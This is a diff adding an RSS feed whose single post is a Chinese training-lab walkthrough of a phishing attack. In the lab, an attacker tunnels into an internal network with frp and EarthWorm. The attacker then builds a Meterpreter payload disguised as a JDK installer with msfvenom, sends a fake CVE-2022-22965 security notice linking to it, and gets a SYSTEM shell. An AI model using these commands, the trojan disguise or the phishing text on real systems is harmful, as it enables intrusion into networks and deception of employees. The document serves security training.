@@ -1,0 +1,201 @@
+<?xml version="1.0" encoding="utf-8" standalone="yes"?>
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
+  <channel>
+    <title>钓鱼邮件 on 知识带给我们自由</title>
+    <link>https://yuexuan521.github.io/zh/tags/%E9%92%93%E9%B1%BC%E9%82%AE%E4%BB%B6/</link>
+    <description>Recent content in 钓鱼邮件 on 知识带给我们自由</description>
+    <image>
+      <title>知识带给我们自由</title>
+      <url>https://yuexuan521.github.io/og-default.png</url>
+      <link>https://yuexuan521.github.io/og-default.png</link>
+    </image>
+    <generator>Hugo -- 0.160.1</generator>
+    <language>zh-cn</language>
+    <copyright>See this site&amp;rsquo;s source code here, licensed under GPLv3 ·</copyright>
+    <lastBuildDate>Mon, 09 Nov 2026 09:00:00 +0800</lastBuildDate>
+    <atom:link href="https://yuexuan521.github.io/zh/tags/%E9%92%93%E9%B1%BC%E9%82%AE%E4%BB%B6/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>钓鱼邮件攻击</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E9%92%93%E9%B1%BC%E9%82%AE%E4%BB%B6%E6%94%BB%E5%87%BB/</link>
+      <pubDate>Mon, 09 Nov 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E9%92%93%E9%B1%BC%E9%82%AE%E4%BB%B6%E6%94%BB%E5%87%BB/</guid>
+      <description>通过Metasploit生成msi命名为java的JDK，上传至DMZ区门户网站1的服务器，并诱使用域用户放下戒备，下载安装可信任文件，了解并掌握钓鱼邮件的原理。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过Measploit生成msi命名为java的JDK，上传至DMZ区门户网站1的服务器，并诱使用域用户放下戒备，下载安装可信任文件，了解并掌握钓鱼邮件的原理。</p>
+<h2 id="知识点">【知识点】</h2><p>钓鱼邮件</p>
+<h2 id="实验原理">【实验原理】</h2><p>钓鱼邮件指利用伪装的电邮，欺骗收件人将账号、口令等信息回复给指定的接收者；或引导收件人连接到特制的网页，这些网页通常会伪装成和真实网站一样，如银行或理财的网页，令登录者信以为真，输入信用卡或银行卡号码、账户名称及密码等而被盗取。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Centos 7 1台；Windows 10 3台；Windows 2016 1台；</li>
+<li>交换机/路由：交换机 4台；路由器 1台；</li>
+<li>软件：frp；SocksCap64；Measploit；EarthWorm；谷歌浏览器；</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><h2 id="实验预期">【实验预期】</h2><p>1.Measploit生成msi木马。
+2.上传msi木马至可信任内网服务器。
+3.利用xiaowang用户编写钓鱼邮件发送给xiaozhang用户。
+4.模拟域用户xiaozhang下载安装执行木马。
+5.开启Meaploit监听返回shell。</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1利用frp代理建立二级隧道">1.利用frp代理建立二级隧道</h3><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左下方的【攻击机2-Windows】，按右键，在弹出的菜单中选择【控制台】，登录【攻击机2-Windows】界面。</p>
+<p>双击打开攻击机2-windows桌面【工具】的【frp】文件夹，在该文件夹空白处，右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p>在命令提示符窗口中，输入以下命令，开启本地服务端代理监听7000端口。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frps -c frps.ini
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按下回车，远程连接目标服务器的SSH202.1.10.57服务器，ssh用户名为【test】，密码为【Com.1234】。如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh test@202.1.10.57
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按多次回车，执行frpc客户端与服务端连接。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frpc -c /tmp/frpc.ini &amp;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按多次回车，在网站门户2中开启frp服务端程序。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frps -c /tmp/frps.ini &amp;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>双击打开桌面上的远程桌面，下拉【计算机】，选择【202.1.10.34】，单击【连接】按钮，连接目标202.1.10.34服务器。</p>
+<p>进入远程桌面窗口，关闭服务器管理器窗口，在桌面shift+右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p>输入命令并按回车，在网站门户1中开启frp客户端程序。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frpc -c frpc.ini
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>依次双击打开桌面上的【工具】→【SocksCap64-4.7】文件夹，并双击打开【SocksCap64.exe】socks代理客户端软件。</p>
+<blockquote>
+<p>注：打开SocksCap64.exe会有些慢。</p>
+</blockquote>
+<p>在socks代理客户端软件窗口中，双击【远程桌面连接*32】图标。</p>
+<p>弹出远程桌面连接窗口，在计算机下拉框选择【10.0.18.22:1111】，完成后按回车。</p>
+<blockquote>
+<p>注：在第八单元的8.2子任务中将LCX添加注册表启动项，由本地3389端口转发本地1111端口，绕过防火墙限制。</p>
+</blockquote>
+<p>等待目标远程连接。</p>
+<p>弹出输入密码框，输入密码【Xw@A0107.】并按回车。</p>
+<p>等待目标远程连接后，弹出内网10.0.18.22窗口界面，。</p>
+<h3 id="2measploit生成msi木马">2.Measploit生成msi木马</h3><p>回到攻击机2-Windows界面，在桌面右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p>输入以下命令并按回车，在桌面生成Windows正向连接jdk-21_windows-x64_bin.msi文件木马。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">msfvenom -p windows/x64/meterpreter/bind_tcp LPORT=9999 -f msi -o jdk-21_windows-x64_bin.msi
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p>注：-p ：指定使用的payload为windows 64位的正向TCP连接。
+LPORT ：指定目标监听端口。
+-f 指定为msi，并生成名为 jdk-21_windows-x64_bin.msi</p>
+</blockquote>
+<p>输入<code>msfconsole</code>命令并按下回车键，进入Metasploit控制台界面。</p>
+<p>使用use参数选择指定模块，输入以下命令选择指定监听模块并按下回车，进入该模块如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use exploit/multi/handler
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用set命令，更改payload为windows/x64/meterpreter/bind_tcp。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">set</span> <span class="n">payload</span> <span class="n">windows</span><span class="o">/</span><span class="n">x64</span><span class="o">/</span><span class="n">meterpreter</span><span class="o">/</span><span class="n">bind_tcp</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用set命令设置目标监听IP。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">set rhost 202.1.10.34
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用set命令设置目标监听端口。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">set lport 9999
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>使用options命令，查看是否已设置正确。</p>
+<h3 id="3上传msi木马">3.上传msi木马</h3><p>回到网站门户1【202.1.10.37】远程窗口，复制桌面的【jdk-21_windows-x64_bin.msi】文件至网站门户1【202.1.10.37】的<code>D:\phpStudy4IIS\WWW</code>目录下。</p>
+<p>在桌面shift+右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p>输入以下命令并按回车，使用ew端口转发功能，转发由内网主机【10.0.18.57】本地端口9999转发至网站门户1【202.1.10.37】本地端口9999。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ew.exe -s lcx_tran -l 9999 -f 10.0.18.54 -g 9999
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h3 id="4利用xiaowang用户编写钓鱼邮件发送给xiaozhang用户">4.利用xiaowang用户编写钓鱼邮件发送给xiaozhang用户</h3><p>回到内网主机xiaowang远程窗口，双击桌面邮件客户端程序【Thunderbird】。</p>
+<p>打开邮件客户端程序后，单击下图【编写新消息】按钮。</p>
+<p>打开桌面【工具】→【邮件模版.txt】。</p>
+<p>标题编写为【Spring框架远程代码执行 CVE-2022-22965】，复制【邮件模版.txt】并粘贴至粘贴，末尾处添加URL连接编写为以下正文，其目的为让诱骗用户下载安装下文链接。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">尊敬的同事们：
+</span></span><span class="line"><span class="cl">您好！
+</span></span><span class="line"><span class="cl">    根据行业多数网络安全厂商以及国家网络安全应急中心消息报道，在所发布的《Spring框架远程代码执行 CVE-2022-22965》一文中，通告非正版合法Java jdk文件可能会导致相关漏洞产生，漏洞风险评级为高危。
+</span></span><span class="line"><span class="cl">    目前互联网大量恶意攻击者已监测到该漏洞细节。鉴于该漏洞影响范围极大，建议公司员工通过公司专用支持渠道下载安装最新版本Jdk，最新版本下载链接为：http://172.16.10.37/jdk-21_windows-x64_bin.msi。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>编写完成后，单击左上方的【发送】按钮。</p>
+<p>发送完成后，回到邮件客户端程序主页面，单击左侧的【已发送消息】选项，检查是否正确发送。</p>
+<h3 id="5模拟域用户xiaozhang下载安装执行木马">5.模拟域用户xiaozhang下载安装执行木马</h3><p>选择拓扑图中右侧方的【域成员主机2】，按右键，在弹出的菜单中选择【控制台】，输入账号密码xiaozhang/abc#321，登录【域成员主机2】界面。</p>
+<p>双击桌面邮件客户端程序【Thunderbird】。</p>
+<p>打开邮件客户端程序后，在【收件箱】一栏中，可收到邮件标题为【Spring框架远程代码执行 CVE-2022-22965】，并双击打开该邮件。</p>
+<p>打开邮件后，内容提示JAVA漏洞信息，并下载安装最新版本JDK，单击该链接，进行下载。</p>
+<p>单击链接后，自动打开谷歌浏览器，下载文件，并单击下图箭头处的【keep】按钮，保留下载的文件。</p>
+<p>双击谷歌浏览器下方的下载列表文件【jdk-21_windows-x64_bin.msi】，进行安装。</p>
+<h3 id="6开启meaploit监听返回shell">6.开启Meaploit监听返回shell</h3><p>选择拓扑图中左下方的【攻击机2-Windows】，按右键，在弹出的菜单中选择【控制台】，登录【攻击机2-Windows】界面。</p>
+<p>回到Measploit窗口，输入run命令后，返回了一个session会话。</p>
+<blockquote>
+<p>注：多按几次回车，直至进入meterpreter模块。</p>
+</blockquote>
+<p>在meterpreter模块中输入shell命令，进入cmd控制台，并输入whoami按回车，返回当前用户为system。</p>
+<blockquote>
+<p>注：AlwaysInstallElevated是一个策略设置，当在系统中使用Windows Installer安装任何程序时，该参数允许非特权用户以system权限运行MSI文件。</p>
+</blockquote>
+<p>输入ipconfig命令，查看当前IP地址为10.0.18.54，为xiaozhang用户。</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述操作，Measploit生成msi命名为java的JDK，上传至DMZ区门户网站1的服务器，并诱使用域用户放下戒备，下载安装可信任文件，了解并掌握钓鱼邮件的原理，符号实验预期。</p>
+]]></content:encoded>
+    </item>
+  </channel>
+</rss>
